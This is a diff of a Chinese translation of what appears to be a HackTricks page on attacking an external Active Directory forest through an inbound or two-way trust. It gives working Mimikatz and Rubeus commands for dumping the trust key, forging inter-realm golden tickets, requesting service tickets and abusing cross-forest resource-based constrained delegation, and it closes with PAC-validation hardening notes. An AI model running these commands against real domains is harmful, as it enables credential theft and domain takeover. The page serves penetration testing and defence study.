@@ -1,12 +1,13 @@
-# 外部 Forest Domain - OneWay (Inbound) 或双向
+# <span class="translation-source-anchor" id="外部-forest-domain---oneway-inbound-或双向"></span><span class="translation-source-anchor" id="external-forest-domain---oneway-inbound-or-bidirectional"></span>外部林域 - 单向（入站）或双向
 
 {{#include ../../banners/hacktricks-training.md}}
 
-在此场景中，外部 domain 信任你（或双方互相信任），因此你可以获得对其的某种访问权限。
+在这种情况下，一个外部域信任你（或者双方相互信任），因此你可以获得对该域的某种访问权限。
 
-## 枚举
+## <span class="translation-source-anchor" id="enumeration"></span>枚举
 
 首先，你需要**枚举**该**信任关系**：
+
 ```bash
 Get-DomainTrust
 SourceName      : a.domain.local   --> Current domain
@@ -31,7 +32,7 @@ GroupDistinguishedName  : CN=Administrators,CN=Builtin,DC=domain,DC=external
 MemberDomain            : domain.external
 MemberName              : S-1-5-21-3263068140-2042698922-2891547269-1133
 MemberDistinguishedName : CN=S-1-5-21-3263068140-2042698922-2891547269-1133,CN=ForeignSecurityPrincipals,DC=domain,
-DC=external
+                          DC=external
 
 # Get name of the principal in the current domain member of the cross-domain group
 ConvertFrom-SID S-1-5-21-3263068140-2042698922-2891547269-1133
@@ -59,44 +60,51 @@ IsDomain     : True
 # Additional trust hygiene checks (AD RSAT / AD module)
 Get-ADTrust -Identity domain.external -Properties SelectiveAuthentication,SIDFilteringQuarantined,SIDFilteringForestAware,TGTDelegation,ForestTransitive
 ```
-> `SelectiveAuthentication`/`SIDFiltering*` 让你可以快速判断跨 forest abuse paths（RBCD、SIDHistory）是否可能在无需额外前提条件的情况下生效。<sup>[[2]](#references)</sup>
 
-在之前的 enumeration 中发现，用户 **`crossuser`** 属于 **`External Admins`** 组，并且在外部 domain 的 **DC** 中拥有 **Admin access**。
+> `SelectiveAuthentication`/`SIDFiltering*` 可让你快速判断跨林滥用路径（RBCD、SIDHistory）是否可能在无需额外前提条件的情况下奏效。<sup>[[2]](#references)</sup>
 
-## Initial Access
+在前面的枚举中发现，用户 **`crossuser`** 属于 **`External Admins`** 组，而该组对**外部域的 DC** 拥有**管理员访问权限**。
 
-如果你**无法**发现你的用户在其他 domain 中拥有任何**特殊** access，仍然可以回到 AD Methodology，尝试从**非特权用户**进行 **privesc**（例如 kerberoasting）：
+## <span class="translation-source-anchor" id="initial-access"></span>初始访问
 
-你可以使用 **Powerview functions**，通过 `-Domain` 参数对**其他 domain**进行 **enumerate**，例如：
+如果你**未能**发现自己的用户在另一个域中具有任何**特殊**访问权限，仍可以回到 AD 方法论，尝试**从低权限用户提升权限**（例如通过 kerberoasting）：
+
+你可以使用 **Powerview 函数**，通过 `-Domain` 参数**枚举** **另一个域**，如下所示：
+
 ```bash
 Get-DomainUser -SPN -Domain domain_name.local | select SamAccountName
 ```
+
+
 {{#ref}}
 ./
 {{#endref}}
 
-## 冒充
+## <span class="translation-source-anchor" id="冒充"></span><span class="translation-source-anchor" id="impersonation"></span>身份冒充
 
-### 登录
+### <span class="translation-source-anchor" id="logging-in"></span>登录
 
-使用拥有外部域访问权限的用户凭据，通过常规方法，你应该能够访问：
+使用常规方法，凭借有权访问外部域的用户凭据，你应该能够访问：
+
 ```bash
 Enter-PSSession -ComputerName dc.external_domain.local -Credential domain\administrator
 ```
-### SID History Abuse
 
-你还可以跨 forest trust abuse [**SID History**](sid-history-injection.md)。
+### <span class="translation-source-anchor" id="sid-history-abuse"></span>SID 历史滥用
 
-如果用户从 **一个 forest 迁移到另一个 forest**，且未启用 **SID Filtering**，则可以**添加来自另一个 forest 的 SID**；在用户**跨 trust 进行身份验证**时，此 **SID** 将被**添加到用户的 token** 中。
+你还可以跨林信任滥用 [**SID 历史**](sid-history-injection.md)。
+
+如果用户**从一个林迁移到另一个林**，并且**未启用 SID 过滤**，就可以**添加来自另一个林的 SID**；当用户**跨信任关系**进行身份验证时，这个 **SID** 将被**添加**到**用户的令牌**中。
 
 > [!WARNING]
-> 提醒一下，你可以使用以下命令获取 signing key：
+> 提醒一下，你可以通过以下方式获取签名密钥：
 >
 > ```bash
 > Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.domain.local
 > ```
 
-你可以使用 **trusted** key **签名**，从而**伪装成**当前 domain 中的用户生成 **TGT**。
+你可以**使用**该**受信任的**密钥，签署一个**冒充当前域用户的 TGT**。
+
 ```bash
 # Get a TGT for the cross-domain privileged user to the other domain
 Invoke-Mimikatz -Command '"kerberos::golden /user:<username> /domain:<current domain> /SID:<current domain SID> /rc4:<trusted key> /target:<external.domain> /ticket:C:\path\save\ticket.kirbi"'
@@ -107,7 +115,9 @@ Rubeus.exe asktgs /service:cifs/dc.domain.external /domain:dc.domain.external /d
 
 # Now you have a TGS to access the CIFS service of the domain controller
 ```
-### 完整地冒充用户
+
+### <span class="translation-source-anchor" id="完整地冒充用户"></span><span class="translation-source-anchor" id="full-way-impersonating-the-user"></span>完整方式：冒充用户
+
 ```bash
 # Get a TGT of the user with cross-domain permissions
 Rubeus.exe asktgt /user:crossuser /domain:sub.domain.local /aes256:70a673fa756d60241bd74ca64498701dbb0ef9c5fa3a93fe4918910691647d80 /opsec /nowrap
@@ -121,9 +131,11 @@ Rubeus.exe asktgs /service:cifs/dc.domain.external /domain:dc.domain.external /d
 
 # Now you have a TGS to access the CIFS service of the domain controller
 ```
-### Cross-forest RBCD when you control a machine account in the trusting forest (no SID filtering / selective auth)
 
-如果你的 foreign principal (FSP) 将你置于一个能够在 trusting forest 中写入 computer objects 的 group 中（例如 `Account Operators`、自定义 provisioning group），你可以在该 forest 的 target host 上配置 **Resource-Based Constrained Delegation**，并 impersonate 其中的任意 user：
+### <span class="translation-source-anchor" id="cross-forest-rbcd-when-you-control-a-machine-account-in-the-trusting-forest-no-sid-filtering--selective-auth"></span>控制信任林中的计算机账户时，跨林利用 RBCD（无 SID 过滤或选择性身份验证）
+
+如果你的外部安全主体（FSP）使你成为信任林中某个可写入计算机对象的组的成员（例如 `Account Operators` 或自定义预配组），你就可以在该林的目标主机上配置 **基于资源的约束委派**，并冒充该林中的任意用户：
+
 ```bash
 # 1) From the trusted domain, create or compromise a machine account (MYLAB$) you control
 # 2) In the trusting forest (domain.external), set msDS-AllowedToAct on the target host for that account
@@ -134,15 +146,16 @@ Set-DomainObject victim-host$ -Set @{'msds-allowedtoactonbehalfofotheridentity'=
 # 3) Use the inter-forest TGT to perform S4U to victim-host$ and get a CIFS ticket as DA of the trusting forest
 Rubeus.exe s4u /ticket:interrealm_tgt.kirbi /impersonate:EXTERNAL\Administrator /target:victim-host.domain.external /protocol:rpc
 ```
-只有在 **SelectiveAuthentication 已禁用** 且 **SID filtering** 未剥离你所控制的 SID 时，这种方法才有效。这是一条快速的横向移动路径，无需伪造 SIDHistory，并且在 trust review 中经常被遗漏。<sup>[[2]](#references)</sup>
 
-### PAC 验证加固
+这仅在 **SelectiveAuthentication 已禁用** 且 **SID 过滤** 不会移除你所控制的 SID 时才有效。这是一条快速横向移动路径，无需伪造 SIDHistory，而且在信任关系审查中经常被忽略。<sup>[[2]](#references)</sup>
 
-针对 **CVE-2024-26248**/**CVE-2024-29056** 的 PAC 签名验证更新，增加了对跨 forest ticket 的签名强制要求。在 **Compatibility mode** 中，伪造的 inter-realm PAC/SIDHistory/S4U 路径在未打补丁的 DC 上仍可能有效。在 **Enforcement mode** 中，跨越 forest trust 的未签名或被篡改的 PAC 数据会被拒绝，除非你同时持有目标 forest trust key。注册表覆盖项（`PacSignatureValidationLevel`、`CrossDomainFilteringLevel`）在仍可用期间可能削弱此保护。<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="pac-validation-hardening"></span>PAC 验证加固
+
+针对 **CVE-2024-26248**/**CVE-2024-29056** 的 PAC 签名验证更新，对跨林票据强制执行签名要求。在 **兼容模式** 下，伪造的跨领域 PAC/SIDHistory/S4U 路径在未打补丁的 DC 上仍可能有效。在 **强制模式** 下，跨越林信任关系的未签名或遭篡改的 PAC 数据会被拒绝，除非你还持有目标林的信任密钥。注册表覆盖项（`PacSignatureValidationLevel`、`CrossDomainFilteringLevel`）在仍可用期间可能削弱这一保护。<sup>[[1]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>参考资料
 
 - [1] [Microsoft KB5037754 – 针对 CVE-2024-26248 和 CVE-2024-29056 的 PAC 验证变更](https://support.microsoft.com/en-au/topic/how-to-manage-pac-validation-changes-related-to-cve-2024-26248-and-cve-2024-29056-6e661d4f-799a-4217-b948-be0a1943fef1)
-- [2] [MS-PAC 规范 – SID filtering 与 claims transformation 详细信息](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280)
+- [2] [MS-PAC 规范 – SID 过滤和声明转换的详细信息](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280)
 
 {{#include ../../banners/hacktricks-training.md}}
